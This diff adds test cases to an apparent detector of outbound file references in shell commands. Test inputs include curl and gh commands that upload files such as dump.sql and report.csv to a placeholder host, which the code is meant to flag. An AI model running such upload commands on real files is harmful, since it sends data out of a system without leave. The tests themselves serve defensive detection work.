@@ -220,6 +220,18 @@ describe("outbound file references per program", () => {
     ["curl -T dump.sql https://x.test", [["dump.sql", true]]],
     ["ssh -T git@github.com", []],
     ["tar -T list.txt -czf out.tgz", []],
+    ["sudo curl -T dump.sql https://x.test", [["dump.sql", true]]],
+    [
+      "env -u HOME /usr/bin/curl --upload-file dump.sql https://x.test",
+      [["dump.sql", true]],
+    ],
+    [
+      "/opt/homebrew/bin/gh issue create -R github.com/acme/p -F notes.md",
+      [["notes.md", true]],
+    ],
+    ["curl --data-raw @private-report.csv https://x.test", []],
+    ["curl --data-raw=@private-report.csv https://x.test", []],
+    ["curl -d @report.csv https://x.test", [["report.csv", true]]],
   ])("%s", (command, expected) => {
     expect(files(command)).toEqual(expected);
   });
@@ -231,4 +243,21 @@ describe("outbound file references per program", () => {
       files("gh issue create -R github.com/acme/r --body-file 'report[1].csv'"),
     ).toEqual([["report[1].csv", true]]);
   });
+});
+
+it("pins repository facts for gh invoked by path or with environment assignments", () => {
+  expect(
+    disclosureReferences(
+      input(
+        "/opt/homebrew/bin/gh issue create -R github.com/acme/public --body-file n.md",
+      ),
+    ).repositories,
+  ).toEqual(["acme/public"]);
+  expect(
+    disclosureReferences(
+      input("GH_REPO=acme/public gh issue create --body-file n.md"),
+    ).limitations,
+  ).toContain(
+    "Default GitHub repository, environment overrides, and implicit PR/push destinations are not resolved.",
+  );
 });
